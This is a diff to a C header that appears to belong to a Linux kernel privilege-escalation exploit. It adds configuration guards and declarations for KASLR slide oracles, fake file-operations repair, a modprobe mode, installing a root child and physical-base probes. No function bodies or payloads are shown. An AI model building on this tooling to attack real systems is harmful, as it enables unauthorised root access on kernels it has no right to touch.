@@ -72,7 +72,12 @@
 #define KERNELSNITCH_MTE_ENABLED 0
 #endif
 #define MM_PARTIALS 5
+#ifndef CORE
 #define CORE 0
+#endif
+#ifndef SLIDE_PSELECT_WORD_SHIFT
+#define SLIDE_PSELECT_WORD_SHIFT 0
+#endif
 #ifndef KSNITCH_COLLISIONS
 #define KSNITCH_COLLISIONS 4
 #endif
@@ -324,12 +329,19 @@ extern uintptr_t slide_p0_offset;
 extern uintptr_t slide_oracle_parent;
 extern uintptr_t slide_oracle_target;
 extern uintptr_t p0_gate_page_struct;
+extern int p0_gate_pipe_index;
 extern uintptr_t p0_probe_page_struct;
 extern uintptr_t fops_data_probe_addr;
+extern uintptr_t ks_mm_window_hint;
+void ks_mm_hint_save(uintptr_t value);
+uintptr_t ks_mm_hint_load(void);
+void ks_mm_hint_clear(void);
 extern int fops_data_probe_active;
 extern int data_alias_uses_slide;
 extern int data_addr_canonical;
 extern int slide_p0_session_fresh;
+extern int rmg_modprobe_mode;
+extern uintptr_t rmg_fops_target_delta;
 extern int memfd_leak;
 
 int run_exploit(int argc, char **argv);
@@ -423,6 +435,8 @@ int repair_fake_fops_llseek(int fd);
 int restore_slide_boot_id(int fd);
 int install_child_root(int fd);
 int try_cfi_stage(void);
+void phys_base_anchor_probe(int fd);
+void phys_base_scan_probe(int fd);
 
 
 
